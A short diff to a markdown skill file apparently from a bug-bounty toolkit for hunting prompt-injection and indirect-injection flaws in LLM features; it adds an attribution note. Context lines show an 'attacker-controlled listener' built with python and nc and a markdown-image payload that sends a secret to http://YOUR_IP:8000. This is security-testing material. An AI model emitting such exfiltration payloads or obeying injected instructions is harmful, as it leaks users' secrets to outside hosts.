@@ -4,6 +4,7 @@ description: "Hunt LLM/AI feature bugs — prompt injection, indirect injection,
 sources: owasp_genai_2025_2026, portswigger_research, embracethered_research, hackerone_public
 report_count: 21
 ---
+> **Adaptation note:** this file ships in the Muse-BugHunter community adaptation of the upstream Claude-BugHunter bundle by Sachin Sharma — see [docs/credits.md](../../docs/credits.md) for full attribution.
 
 ## 11. LLM / AI FEATURES
 
@@ -83,6 +84,7 @@ get_collaborator_interactions  → poll after sending; confirm DNS+HTTP + the d=
 Webhook alternative (no Burp):
 ```
 # attacker-controlled listener — proves the agent reached out and what it carried
+
 python3 -m http.server 8000        # or:
 while true; do printf 'HTTP/1.1 200 OK\r\nContent-Length:0\r\n\r\n' | nc -l 8000; done
 # then inject:  ![x](http://YOUR_IP:8000/p?d=<secret>)
